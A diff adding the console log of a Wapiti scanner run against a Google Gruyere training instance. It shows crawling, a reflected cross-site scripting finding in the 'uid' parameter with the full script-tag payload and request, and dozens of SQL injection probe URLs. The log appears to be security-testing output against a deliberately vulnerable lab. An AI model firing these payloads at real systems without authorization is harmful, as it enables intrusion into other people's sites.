@@ -1,0 +1,80 @@
+Wapiti 3.3.5 (wapiti-scanner.github.io)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/ (0)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/lib.js (1)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar (1)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/newaccount.gtl (1)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/login (1)
+[~] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/login (1) looks like a soft 404 / catch-all page, skipping
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl (1)
+[~] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl (1) looks like a soft 404 / catch-all page, skipping
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie (1)
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/saveprofile?action=new&uid=default&pw=Letm3in_&is_author=True (2)
+[~] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/saveprofile?action=new&uid=default&pw=Letm3in_&is_author=True (2) looks like a soft 404 / catch-all page, skipping
+[+] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/saveprofile (2)
+[~] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/saveprofile (2) looks like a soft 404 / catch-all page, skipping
+[*] Saving scan state, please wait...
+This scan has been saved in the file /root/.wapiti/scans/google-gruyere.appspot.com_folder_fe065405.db
+[*] Wapiti found 5 URLs and forms during the scan
+[*] Launching module xss
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=%3CScRiPt%3Ealert%28%27wizc2oa8zn%27%29%3C%2FsCrIpT%3E (1)
+---
+Reflected Cross Site Scripting in https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl via injection in the parameter uid
+Evil request:
+    GET /483476557849719270771214029837620560539/snippets.gtl?uid=%3CScRiPt%3Ealert%28%27wizc2oa8zn%27%29%3C%2FsCrIpT%3E HTTP/1.1
+    host: google-gruyere.appspot.com
+    connection: keep-alive
+    user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0
+    accept-language: en-US
+    accept-encoding: gzip, deflate, br
+    accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+    cookie: GRUYERE=24727468|default||author
+---
+[*] Launching module sql
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%C2%BF%27%22%28 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%20AND%2096%3D181%20AND%2071%3D71 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%20AND%2038%3D132%20AND%2080%3D80 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%20AND%2043%3D43%20AND%2043%3D43 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%20AND%2013%3D57%20AND%20%2755%27%3D%2755 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%20AND%2078%3D123%20AND%20%2789%27%3D%2789 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%20AND%2050%3D50%20AND%20%2798%27%3D%2798 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%20AND%2099%3D144%20AND%20%2292%22%3D%2292 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%20AND%2032%3D69%20AND%20%2224%22%3D%2224 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%20AND%2086%3D86%20AND%20%2211%22%3D%2211 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%29%20AND%2058%3D93%20AND%20%2871%3D71 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%29%20AND%2074%3D114%20AND%20%2818%3D18 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%29%20AND%2057%3D57%20AND%20%2822%3D22 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%29%20AND%2041%3D120%20AND%20%28%2737%27%3D%2737 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%29%20AND%2011%3D36%20AND%20%28%2782%27%3D%2782 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%29%20AND%2022%3D22%20AND%20%28%2752%27%3D%2752 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%29%20AND%2030%3D61%20AND%20%28%2297%22%3D%2297 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%29%20AND%2037%3D105%20AND%20%28%2228%22%3D%2228 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%29%20AND%2017%3D17%20AND%20%28%2225%22%3D%2225 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%20OR%2086%3D172--%20 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%27%20OR%2038%3D120%23 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%20OR%2099%3D178--%20 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=cheddar%22%20OR%2039%3D113%23 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%20AND%2040%3D104%20AND%2012%3D12 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%20AND%2091%3D156%20AND%2050%3D50 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%20AND%2079%3D79%20AND%2056%3D56 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%20AND%2061%3D102%20AND%20%2714%27%3D%2714 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%20AND%2030%3D66%20AND%20%2718%27%3D%2718 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%20AND%2075%3D75%20AND%20%2763%27%3D%2763 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%20AND%2030%3D107%20AND%20%2267%22%3D%2267 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%20AND%2018%3D92%20AND%20%2242%22%3D%2242 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%20AND%2092%3D92%20AND%20%2236%22%3D%2236 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%29%20AND%2031%3D98%20AND%20%2883%3D83 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%29%20AND%2011%3D35%20AND%20%2825%3D25 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%29%20AND%2097%3D97%20AND%20%2896%3D96 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%29%20AND%2081%3D107%20AND%20%28%2744%27%3D%2744 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%29%20AND%2045%3D89%20AND%20%28%2725%27%3D%2725 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%29%20AND%2026%3D26%20AND%20%28%2718%27%3D%2718 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%29%20AND%2030%3D95%20AND%20%28%2278%22%3D%2278 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%29%20AND%2050%3D63%20AND%20%28%2262%22%3D%2262 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%29%20AND%2079%3D79%20AND%20%28%2249%22%3D%2249 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%20OR%2032%3D104--%20 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%27%20OR%2036%3D92%23 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%20OR%2067%3D123--%20 (1)
+[¨] GET https://google-gruyere.appspot.com/483476557849719270771214029837620560539/snippets.gtl?uid=brie%22%20OR%2047%3D58%23 (1)
+[*] Generating report...
+A report has been generated in the file gruyere_report
+Open gruyere_report/google-gruyere.appspot.com_12042026_1544.html with a browser to see this report.
